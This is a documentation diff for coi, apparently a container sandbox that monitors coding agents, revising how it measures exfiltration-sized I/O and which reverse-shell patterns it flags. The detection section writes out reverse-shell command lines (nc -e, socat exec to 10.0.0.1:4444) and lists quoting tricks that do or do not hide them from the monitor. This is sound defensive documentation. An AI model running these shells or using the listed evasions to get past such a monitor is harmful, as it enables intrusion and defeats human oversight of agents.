@@ -88,7 +88,7 @@ The monitoring system detects multiple threat categories:
 | Data exfiltration (write) | Writing (tar, dd, etc.) past the same two thresholds; there is no separate write setting | HIGH | Pause |
 | /tmp exhaustion | /tmp usage exceeds 80% | WARNING | Alert |
 
-**Note:** The read and write amounts come from the container's cgroup `io.stat`. Where the workspace is on its own disk, only I/O on that disk counts, so installing packages or pulling images does not count as a large workspace read; the alert is titled "Large workspace read detected" (or write). Where coi cannot tell the two apart, all block I/O of the container counts and the alert is titled "Large container I/O read detected" (or write). This is so when the workspace and the container's root filesystem share a disk, when either has no block device of its own (for example a zfs or btrfs storage pool), or when coi cannot read the devices.
+**Note:** The read and write amounts come from the container's cgroup `io.stat`. Where the workspace is on its own disk, only I/O on that disk counts, so installing packages or pulling images does not count as a large workspace read; the alert is titled "Large workspace read detected" (or write). Where coi cannot tell the two apart, all block I/O of the container counts and the alert is titled "Large container I/O read detected" (or write). This is so when the workspace and the container's root filesystem share a disk, when either has no block device of its own (for example a zfs or btrfs storage pool), or when coi cannot read the devices. When all block I/O of the container counts, I/O through a stack of loop, dm or md devices counts once, not once per layer. The total can be too low: separate I/O on two layers of one stack, such as a loop device and the disk below it, can count as one. It can also be too high. Where sysfs does not say which devices are under a device, coi counts that device's I/O on top of the total of the rest of its stack, so the same I/O can count more than once. Some writes count more than once, for example writes to a RAID1 mirror (once per disk), writes to an md RAID10 array (once per mirror copy), writes to an LVM raid0, raid10 or mirror volume with three or more images, and writes through dm-crypt with `no_write_workqueue`.
 
 **Note:** `file_read_rate_mb_per_sec = 0` does not turn the read and write rate check off: coi treats 0 as unset and keeps the value from a lower-priority config file, or the default of 10 MB/s if none sets one. A negative value in `~/.coi/config.toml` turns the rate check off; from a project's `.coi/config.toml` it is ignored with a warning, because it would switch the check off. A profile's `config.toml` rejects a negative value (the schema accepts only 0 or more).
 
@@ -226,10 +226,10 @@ deliberately when you want post-incident forensics.
 
 Reverse-shell detection splits interpreter patterns into two classes:
 
-- **Unambiguous** — `nc -e`, `socat`, `EXEC:`, `/dev/tcp/`, `/dev/udp/`, an
-  interactive shell (`bash -i` / `sh -i`), and socket keywords like
-  `socket.socket` / `fsockopen`. These always fire at CRITICAL, regardless of
-  the setting below; with monitoring on, only `auto_kill_on_critical = false`
+- **Unambiguous** — `nc -e`, `socat`, `EXEC:`, `SYSTEM:`, `/dev/tcp/`,
+  `/dev/udp/`, an interactive shell (`bash -i` / `sh -i`), and socket keywords
+  like `socket.socket` / `fsockopen`. These always fire at CRITICAL, regardless
+  of the setting below; with monitoring on, only `auto_kill_on_critical = false`
   prevents the kill, or the pause of a persistent container.
 - **Interpreter one-liners** — `python -c`, `python3 -c`, `perl -e`, `ruby -e`,
   `php -r`. A coding agent runs these constantly for legitimate work, so they are
@@ -244,17 +244,31 @@ an interpreter, not text in another program's arguments. In each process's
 command line the monitor matches:
 
 - the program and its first argument, by the program's base name and also by
-  the kernel's name for the process;
+  the kernel's name for the process. A program path that carries a space is one
+  program word, so `/tmp/my dir/nc -e /bin/sh 10.0.0.1 4444` and
+  `/tmp/my socat tcp:10.0.0.1:4444 exec:sh` match like the same program under a
+  path without a space;
 - the whole command of an interpreter given inline code (such as `python -c`,
   `perl -e`, `ruby -e`, `php -r` / `-B` / `-R` / `-E`, also with a versioned
   name such as `python3.12` or `php8.3`), and of `powershell`, `pwsh` and
   `socat`;
 - the applet command of `busybox <applet> ...`;
 - the whole command of any program whose first two non-option arguments are a
-  socat network address (such as `tcp:host:port`; a matched pair of quotes
-  anywhere in the host or the port, as in `tcp:127."0.0".1:4444`, does not
-  hide it) and an `EXEC:` or `SYSTEM:` address, in either order: a copied or
-  renamed `socat`;
+  socat network address (such as `tcp:host:port`) and an `EXEC:` or `SYSTEM:`
+  address, in either order: a copied or renamed `socat`. The monitor strips a
+  matched pair of quotes from the address keyword, the host or the port, and
+  drops a backslash and keeps the character after it, so all of these match:
+  `tcp:127."0.0".1:4444`, `"tcp":host:port`, `'exec':sh`, `t\cp:host:port` and
+  `e\xec:sh`. It drops the backslash even in a spelling socat itself refuses,
+  such as `\tcp:`, so that alerts too. The keyword left after the stripping must
+  still be a socat address keyword:
+  `"tcpSocket":host:port` and `t\cpSocket:host:port` are not socat addresses. A
+  mismatched quote pair is not stripped, so it hides the address when it
+  encloses the keyword, the host, the whole port, or the whole `EXEC:` or
+  `SYSTEM:` word (`"tcp':host:4444`, `tcp:"host':4444`, `tcp:host:"4444'`,
+  `"exec':sh`, `"system':sh`); around the whole network address it does not,
+  and `"tcp:host:4444'` matches. The same stripping applies to the whole
+  command of `socat` itself and to the socat-address test below;
 - each command of a shell's `-c` payload, also behind `eval` and wrappers such
   as `env`, `nohup` or `exec`, matched the same way. A payload nested more than
   4 levels deep is matched as a whole. Comments (from a `#` that starts a word
@@ -284,8 +298,8 @@ matches. In other programs they never match.
 
 A match of `socat` or `powershell` counts only when the process's whole command
 line, not only the matched part, also has a network indicator. A match of
-`EXEC:` counts only when that whole command line names `socat` or has a socat
-address such as `tcp:host:port`.
+`EXEC:` or `SYSTEM:` counts only when that whole command line names `socat` or
+has a socat address such as `tcp:host:port`.
 
 Everyday agent commands that merely *resemble* these patterns are not flagged,
 for example:
